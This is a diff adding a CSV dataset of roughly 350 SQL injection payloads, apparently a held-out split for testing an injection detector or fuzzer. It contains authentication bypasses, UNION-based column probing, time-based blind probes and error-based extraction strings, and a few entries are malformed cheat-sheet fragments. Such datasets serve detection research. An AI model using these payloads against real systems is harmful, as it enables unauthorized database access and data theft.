@@ -1,0 +1,351 @@
+payload,source
+' or ''-',PayloadsAllTheThings_Disjoint
+' or '' ',PayloadsAllTheThings_Disjoint
+' or ''&',PayloadsAllTheThings_Disjoint
+' or ''^',PayloadsAllTheThings_Disjoint
+' or ''*',PayloadsAllTheThings_Disjoint
+' or true--,PayloadsAllTheThings_Disjoint
+""") or true--",PayloadsAllTheThings_Disjoint
+') or true--,PayloadsAllTheThings_Disjoint
+' or 'x'='x,PayloadsAllTheThings_Disjoint
+') or ('x')=('x,PayloadsAllTheThings_Disjoint
+')) or (('x'))=(('x,PayloadsAllTheThings_Disjoint
+""" or ""x""=""x",PayloadsAllTheThings_Disjoint
+""") or (""x"")=(""x",PayloadsAllTheThings_Disjoint
+""")) or ((""x""))=((""x",PayloadsAllTheThings_Disjoint
+or 1=1,PayloadsAllTheThings_Disjoint
+or 1=1--,PayloadsAllTheThings_Disjoint
+or 1=1#,PayloadsAllTheThings_Disjoint
+or 1=1/*,PayloadsAllTheThings_Disjoint
+admin'or 1=1 or ''=',PayloadsAllTheThings_Disjoint
+admin' or 1=1,PayloadsAllTheThings_Disjoint
+admin' or 1=1/*,PayloadsAllTheThings_Disjoint
+admin') or ('1'='1,PayloadsAllTheThings_Disjoint
+admin') or ('1'='1'--,PayloadsAllTheThings_Disjoint
+admin') or ('1'='1'#,PayloadsAllTheThings_Disjoint
+admin') or ('1'='1'/*,PayloadsAllTheThings_Disjoint
+admin') or '1'='1,PayloadsAllTheThings_Disjoint
+admin') or '1'='1'--,PayloadsAllTheThings_Disjoint
+admin') or '1'='1'#,PayloadsAllTheThings_Disjoint
+admin') or '1'='1'/*,PayloadsAllTheThings_Disjoint
+"1234 ' AND 1=0 UNION ALL SELECT 'admin', '81dc9bdb52d04dc20036dbd8313ed055",PayloadsAllTheThings_Disjoint
+"admin"" or ""1""=""1""--",PayloadsAllTheThings_Disjoint
+"admin"" or ""1""=""1""#",PayloadsAllTheThings_Disjoint
+"admin"" or ""1""=""1""/*",PayloadsAllTheThings_Disjoint
+"admin""or 1=1 or """"=""",PayloadsAllTheThings_Disjoint
+"admin"" or 1=1",PayloadsAllTheThings_Disjoint
+"admin"" or 1=1--",PayloadsAllTheThings_Disjoint
+"admin"" or 1=1#",PayloadsAllTheThings_Disjoint
+"admin"" or 1=1/*",PayloadsAllTheThings_Disjoint
+"admin"") or (""1""=""1",PayloadsAllTheThings_Disjoint
+"admin"") or (""1""=""1""--",PayloadsAllTheThings_Disjoint
+"admin"") or (""1""=""1""#",PayloadsAllTheThings_Disjoint
+"admin"") or (""1""=""1""/*",PayloadsAllTheThings_Disjoint
+"admin"") or ""1""=""1",PayloadsAllTheThings_Disjoint
+"admin"") or ""1""=""1""--",PayloadsAllTheThings_Disjoint
+"admin"") or ""1""=""1""#",PayloadsAllTheThings_Disjoint
+"admin"") or ""1""=""1""/*",PayloadsAllTheThings_Disjoint
+1' or 1.e(1) or '1'='1,PayloadsAllTheThings_Disjoint
+"1234 "" AND 1=0 UNION ALL SELECT ""admin"", ""81dc9bdb52d04dc20036dbd8313ed055",PayloadsAllTheThings_Disjoint
+OR 1=0,PayloadsAllTheThings_Disjoint
+OR x=x,PayloadsAllTheThings_Disjoint
+OR x=y,PayloadsAllTheThings_Disjoint
+OR 1=0#,PayloadsAllTheThings_Disjoint
+OR x=x#,PayloadsAllTheThings_Disjoint
+OR x=y#,PayloadsAllTheThings_Disjoint
+OR 1=0--,PayloadsAllTheThings_Disjoint
+OR x=x--,PayloadsAllTheThings_Disjoint
+OR x=y--,PayloadsAllTheThings_Disjoint
+OR 3409=3409 AND ('pytW' LIKE 'pytW,PayloadsAllTheThings_Disjoint
+OR 3409=3409 AND ('pytW' LIKE 'pytY,PayloadsAllTheThings_Disjoint
+HAVING 1=1,PayloadsAllTheThings_Disjoint
+HAVING 1=0,PayloadsAllTheThings_Disjoint
+HAVING 1=1#,PayloadsAllTheThings_Disjoint
+HAVING 1=0#,PayloadsAllTheThings_Disjoint
+HAVING 1=1--,PayloadsAllTheThings_Disjoint
+HAVING 1=0--,PayloadsAllTheThings_Disjoint
+AND 1=1,PayloadsAllTheThings_Disjoint
+AND 1=0,PayloadsAllTheThings_Disjoint
+AND 1=1--,PayloadsAllTheThings_Disjoint
+AND 1=0--,PayloadsAllTheThings_Disjoint
+AND 1=1#,PayloadsAllTheThings_Disjoint
+AND 1=0#,PayloadsAllTheThings_Disjoint
+AND 1=1 AND '%'=',PayloadsAllTheThings_Disjoint
+AND 1=0 AND '%'=',PayloadsAllTheThings_Disjoint
+AND 1083=1083 AND (1427=1427,PayloadsAllTheThings_Disjoint
+AND 7506=9091 AND (5913=5913,PayloadsAllTheThings_Disjoint
+AND 1083=1083 AND ('1427=1427,PayloadsAllTheThings_Disjoint
+AND 7506=9091 AND ('5913=5913,PayloadsAllTheThings_Disjoint
+AND 7300=7300 AND 'pKlZ'='pKlZ,PayloadsAllTheThings_Disjoint
+AND 7300=7300 AND 'pKlZ'='pKlY,PayloadsAllTheThings_Disjoint
+AND 7300=7300 AND ('pKlZ'='pKlZ,PayloadsAllTheThings_Disjoint
+AND 7300=7300 AND ('pKlZ'='pKlY,PayloadsAllTheThings_Disjoint
+AS INJECTX WHERE 1=1 AND 1=1,PayloadsAllTheThings_Disjoint
+AS INJECTX WHERE 1=1 AND 1=0,PayloadsAllTheThings_Disjoint
+AS INJECTX WHERE 1=1 AND 1=1#,PayloadsAllTheThings_Disjoint
+AS INJECTX WHERE 1=1 AND 1=0#,PayloadsAllTheThings_Disjoint
+AS INJECTX WHERE 1=1 AND 1=1--,PayloadsAllTheThings_Disjoint
+AS INJECTX WHERE 1=1 AND 1=0--,PayloadsAllTheThings_Disjoint
+WHERE 1=1 AND 1=1,PayloadsAllTheThings_Disjoint
+WHERE 1=1 AND 1=0,PayloadsAllTheThings_Disjoint
+WHERE 1=1 AND 1=1#,PayloadsAllTheThings_Disjoint
+WHERE 1=1 AND 1=0#,PayloadsAllTheThings_Disjoint
+WHERE 1=1 AND 1=1--,PayloadsAllTheThings_Disjoint
+WHERE 1=1 AND 1=0--,PayloadsAllTheThings_Disjoint
+ORDER BY 1--,PayloadsAllTheThings_Disjoint
+ORDER BY 2--,PayloadsAllTheThings_Disjoint
+ORDER BY 3--,PayloadsAllTheThings_Disjoint
+ORDER BY 4--,PayloadsAllTheThings_Disjoint
+ORDER BY 5--,PayloadsAllTheThings_Disjoint
+ORDER BY 6--,PayloadsAllTheThings_Disjoint
+ORDER BY 7--,PayloadsAllTheThings_Disjoint
+ORDER BY 8--,PayloadsAllTheThings_Disjoint
+ORDER BY 9--,PayloadsAllTheThings_Disjoint
+ORDER BY 10--,PayloadsAllTheThings_Disjoint
+ORDER BY 11--,PayloadsAllTheThings_Disjoint
+ORDER BY 12--,PayloadsAllTheThings_Disjoint
+ORDER BY 13--,PayloadsAllTheThings_Disjoint
+ORDER BY 14--,PayloadsAllTheThings_Disjoint
+ORDER BY 15--,PayloadsAllTheThings_Disjoint
+ORDER BY 16--,PayloadsAllTheThings_Disjoint
+ORDER BY 17--,PayloadsAllTheThings_Disjoint
+ORDER BY 18--,PayloadsAllTheThings_Disjoint
+ORDER BY 19--,PayloadsAllTheThings_Disjoint
+ORDER BY 20--,PayloadsAllTheThings_Disjoint
+ORDER BY 21--,PayloadsAllTheThings_Disjoint
+ORDER BY 22--,PayloadsAllTheThings_Disjoint
+ORDER BY 23--,PayloadsAllTheThings_Disjoint
+ORDER BY 24--,PayloadsAllTheThings_Disjoint
+ORDER BY 25--,PayloadsAllTheThings_Disjoint
+ORDER BY 26--,PayloadsAllTheThings_Disjoint
+ORDER BY 27--,PayloadsAllTheThings_Disjoint
+ORDER BY 28--,PayloadsAllTheThings_Disjoint
+ORDER BY 29--,PayloadsAllTheThings_Disjoint
+ORDER BY 30--,PayloadsAllTheThings_Disjoint
+ORDER BY 31337--,PayloadsAllTheThings_Disjoint
+ORDER BY 1#,PayloadsAllTheThings_Disjoint
+ORDER BY 2#,PayloadsAllTheThings_Disjoint
+ORDER BY 3#,PayloadsAllTheThings_Disjoint
+ORDER BY 4#,PayloadsAllTheThings_Disjoint
+ORDER BY 5#,PayloadsAllTheThings_Disjoint
+ORDER BY 6#,PayloadsAllTheThings_Disjoint
+ORDER BY 7#,PayloadsAllTheThings_Disjoint
+ORDER BY 8#,PayloadsAllTheThings_Disjoint
+ORDER BY 9#,PayloadsAllTheThings_Disjoint
+ORDER BY 10#,PayloadsAllTheThings_Disjoint
+ORDER BY 11#,PayloadsAllTheThings_Disjoint
+ORDER BY 12#,PayloadsAllTheThings_Disjoint
+ORDER BY 13#,PayloadsAllTheThings_Disjoint
+ORDER BY 14#,PayloadsAllTheThings_Disjoint
+ORDER BY 15#,PayloadsAllTheThings_Disjoint
+ORDER BY 16#,PayloadsAllTheThings_Disjoint
+ORDER BY 17#,PayloadsAllTheThings_Disjoint
+ORDER BY 18#,PayloadsAllTheThings_Disjoint
+ORDER BY 19#,PayloadsAllTheThings_Disjoint
+ORDER BY 20#,PayloadsAllTheThings_Disjoint
+ORDER BY 21#,PayloadsAllTheThings_Disjoint
+ORDER BY 22#,PayloadsAllTheThings_Disjoint
+ORDER BY 23#,PayloadsAllTheThings_Disjoint
+ORDER BY 24#,PayloadsAllTheThings_Disjoint
+ORDER BY 25#,PayloadsAllTheThings_Disjoint
+ORDER BY 26#,PayloadsAllTheThings_Disjoint
+ORDER BY 27#,PayloadsAllTheThings_Disjoint
+ORDER BY 28#,PayloadsAllTheThings_Disjoint
+ORDER BY 29#,PayloadsAllTheThings_Disjoint
+ORDER BY 30#,PayloadsAllTheThings_Disjoint
+ORDER BY 31337#,PayloadsAllTheThings_Disjoint
+ORDER BY 1,PayloadsAllTheThings_Disjoint
+ORDER BY 2,PayloadsAllTheThings_Disjoint
+ORDER BY 3,PayloadsAllTheThings_Disjoint
+ORDER BY 4,PayloadsAllTheThings_Disjoint
+ORDER BY 5,PayloadsAllTheThings_Disjoint
+ORDER BY 6,PayloadsAllTheThings_Disjoint
+ORDER BY 7,PayloadsAllTheThings_Disjoint
+ORDER BY 8,PayloadsAllTheThings_Disjoint
+ORDER BY 9,PayloadsAllTheThings_Disjoint
+ORDER BY 10,PayloadsAllTheThings_Disjoint
+ORDER BY 11,PayloadsAllTheThings_Disjoint
+ORDER BY 12,PayloadsAllTheThings_Disjoint
+ORDER BY 13,PayloadsAllTheThings_Disjoint
+ORDER BY 14,PayloadsAllTheThings_Disjoint
+ORDER BY 15,PayloadsAllTheThings_Disjoint
+ORDER BY 16,PayloadsAllTheThings_Disjoint
+ORDER BY 17,PayloadsAllTheThings_Disjoint
+ORDER BY 18,PayloadsAllTheThings_Disjoint
+ORDER BY 19,PayloadsAllTheThings_Disjoint
+ORDER BY 20,PayloadsAllTheThings_Disjoint
+ORDER BY 21,PayloadsAllTheThings_Disjoint
+ORDER BY 22,PayloadsAllTheThings_Disjoint
+ORDER BY 23,PayloadsAllTheThings_Disjoint
+ORDER BY 24,PayloadsAllTheThings_Disjoint
+ORDER BY 25,PayloadsAllTheThings_Disjoint
+ORDER BY 26,PayloadsAllTheThings_Disjoint
+ORDER BY 27,PayloadsAllTheThings_Disjoint
+ORDER BY 28,PayloadsAllTheThings_Disjoint
+ORDER BY 29,PayloadsAllTheThings_Disjoint
+ORDER BY 30,PayloadsAllTheThings_Disjoint
+ORDER BY 31337,PayloadsAllTheThings_Disjoint
+RLIKE (SELECT (CASE WHEN (4346=4346) THEN 0x61646d696e ELSE 0x28 END)) AND 'Txws'=',PayloadsAllTheThings_Disjoint
+RLIKE (SELECT (CASE WHEN (4346=4347) THEN 0x61646d696e ELSE 0x28 END)) AND 'Txws'=',PayloadsAllTheThings_Disjoint
+IF(7423=7424) SELECT 7423 ELSE DROP FUNCTION xcjl--,PayloadsAllTheThings_Disjoint
+IF(7423=7423) SELECT 7423 ELSE DROP FUNCTION xcjl--,PayloadsAllTheThings_Disjoint
+%' AND 8310=8310 AND '%'=',PayloadsAllTheThings_Disjoint
+%' AND 8310=8311 AND '%'=',PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,1,1))='X'",PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,1,1))='M'",PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,2,1))='i'",PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,2,1))='y'",PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,3,1))='c'",PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,3,1))='S'",PayloadsAllTheThings_Disjoint
+"and (select substring(@@version,3,1))='X'",PayloadsAllTheThings_Disjoint
+sleep(5)#,PayloadsAllTheThings_Disjoint
+1 or sleep(5)#,PayloadsAllTheThings_Disjoint
+""" or sleep(5)#",PayloadsAllTheThings_Disjoint
+' or sleep(5)#,PayloadsAllTheThings_Disjoint
+""" or sleep(5)=""",PayloadsAllTheThings_Disjoint
+' or sleep(5)=',PayloadsAllTheThings_Disjoint
+1) or sleep(5)#,PayloadsAllTheThings_Disjoint
+""") or sleep(5)=""",PayloadsAllTheThings_Disjoint
+') or sleep(5)=',PayloadsAllTheThings_Disjoint
+1)) or sleep(5)#,PayloadsAllTheThings_Disjoint
+""")) or sleep(5)=""",PayloadsAllTheThings_Disjoint
+')) or sleep(5)=',PayloadsAllTheThings_Disjoint
+;waitfor delay '0:0:5'--,PayloadsAllTheThings_Disjoint
+);waitfor delay '0:0:5'--,PayloadsAllTheThings_Disjoint
+';waitfor delay '0:0:5'--,PayloadsAllTheThings_Disjoint
+""";waitfor delay '0:0:5'--",PayloadsAllTheThings_Disjoint
+');waitfor delay '0:0:5'--,PayloadsAllTheThings_Disjoint
+""");waitfor delay '0:0:5'--",PayloadsAllTheThings_Disjoint
+));waitfor delay '0:0:5'--,PayloadsAllTheThings_Disjoint
+'));waitfor delay '0:0:5'--,PayloadsAllTheThings_Disjoint
+"""));waitfor delay '0:0:5'--",PayloadsAllTheThings_Disjoint
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24#",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL--",OSS_WebApp_Disjoint_SQLi
+UNION ALL SELECT NULL#,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT CHAR(113)+CHAR(106)+CHAR(122)+CHAR(106)+CHAR(113)+CHAR(110)+CHAR(106)+CHAR(99)+CHAR(73)+CHAR(66)+CHAR(109)+CHAR(119)+CHAR(81)+CHAR(108)+CHAR(88)+CHAR(113)+CHAR(112)+CHAR(106)+CHAR(107)+CHAR(113),NULL--",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9--",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)))--",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(SELECT CHAR(113)+CHAR(106)+CHAR(122)+CHAR(106)+CHAR(113)+(SELECT (CASE WHEN (5650=5650) THEN CHAR(49) ELSE CHAR(48) END))+CHAR(113)+CHAR(112)+CHAR(106)+CHAR(107)+CHAR(113)))",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)+CHAR(112)+CHAR(106)+CHAR(107)+CHAR(113)))#",OSS_WebApp_Disjoint_SQLi
+`	    Backtick,OSS_WebApp_Disjoint_SQLi
+'))||pg_sleep(5)--,OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12",OSS_WebApp_Disjoint_SQLi
++ SLEEP(10) + ',OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26--",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)+CHAR(112)))",OSS_WebApp_Disjoint_SQLi
+"OR 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1000000000/2))))",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28#",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5)",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)+CHAR(88)))",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29#",OSS_WebApp_Disjoint_SQLi
+@@variable	global variable,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",OSS_WebApp_Disjoint_SQLi
+waitfor delay '00:00:05'#,OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)))",OSS_WebApp_Disjoint_SQLi
+@variable	local variable,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23#",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27#",OSS_WebApp_Disjoint_SQLi
+AND (SELECT * FROM (SELECT(SLEEP(5)))nQIP),OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13--",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12--",OSS_WebApp_Disjoint_SQLi
+'''''''''''''UNION SELECT '2,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10--",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15",OSS_WebApp_Disjoint_SQLi
+#	    Hash comment,OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",OSS_WebApp_Disjoint_SQLi
+"1' ORDER BY 1,2--+",OSS_WebApp_Disjoint_SQLi
+'||pg_sleep(5)--,OSS_WebApp_Disjoint_SQLi
+' OR '' = ',OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30--",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6--",OSS_WebApp_Disjoint_SQLi
+%2c(select%20*%20from%20(select(sleep(10)))a),OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25--",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8#",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),""'3'""#",OSS_WebApp_Disjoint_SQLi
+"""))||pg_sleep(5)--",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8#",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)+CHAR(88)+CHAR(88)+CHAR(88)+CHAR(88)))#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28#",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18--",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9#",OSS_WebApp_Disjoint_SQLi
+"AND (SELECT 4523 FROM(SELECT COUNT(*),CONCAT(0x716a7a6a71,(SELECT (ELT(4523=4523,1))),0x71706a6b71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.CHARACTER_SETS GROUP BY x)a)",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)+CHAR(112)+CHAR(106)+CHAR(107)+CHAR(113)))--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL--",OSS_WebApp_Disjoint_SQLi
+||		(double pipe) concatenate,OSS_WebApp_Disjoint_SQLi
+AnD SLEEP(5)--,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15#",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16#",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)+CHAR(88)+CHAR(88)+CHAR(88)))",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21",OSS_WebApp_Disjoint_SQLi
+RANDOMBLOB(500000000/2),OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),""'3",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7",OSS_WebApp_Disjoint_SQLi
+1' ORDER BY 1--+,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24--",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)))",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26#",OSS_WebApp_Disjoint_SQLi
+or SLEEP(5)--,OSS_WebApp_Disjoint_SQLi
+UNION ALL SELECT 1#,OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26#",OSS_WebApp_Disjoint_SQLi
